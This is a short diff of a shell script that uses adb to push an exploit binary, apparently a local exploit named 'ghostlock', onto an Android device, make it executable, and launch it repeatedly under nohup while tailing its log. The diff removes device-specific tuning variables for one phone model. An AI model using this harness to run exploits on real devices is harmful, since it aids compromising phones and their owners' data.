@@ -166,11 +166,6 @@ done
 
 device=$("$ADB" shell getprop ro.product.device 2>/dev/null | tr -d '\r')
 [ -n "$device" ] || die "no device reachable"
-case "$device" in
-  cheyne)
-    GL_ENV="GHOSTLOCK_STAMP_SYNC=1 GHOSTLOCK_STAMP_SWEEP_FAST=1 GHOSTLOCK_RECLAIM_LIFO=1 ${GL_ENV:-}"
-    ;;
-esac
 pick_binary
 "$ADB" push "$BIN" "$REMOTE" >/dev/null 2>&1 || die "cannot copy the exploit to $device"
 "$ADB" shell "chmod 755 $REMOTE" >/dev/null 2>&1
@@ -224,7 +219,7 @@ while [ "$i" -lt "$TRIES" ]; do
   "$ADB" push "$BIN" "$REMOTE" >/dev/null 2>&1 || { bad "push failed"; continue; }
   "$ADB" shell "chmod 755 $REMOTE" >/dev/null 2>&1
 
-  "$ADB" shell "rm -f $LOG; (nohup env ${GL_ENV:-} $REMOTE --no-shell >$LOG 2>&1 &); sleep 1" >/dev/null 2>&1
+  "$ADB" shell "rm -f $LOG; (nohup $REMOTE --no-shell >$LOG 2>&1 &); sleep 1" >/dev/null 2>&1
   "$ADB" shell "sleep 1; tail -f -n +1 $LOG" 2>/dev/null &
   TAIL=$!
 
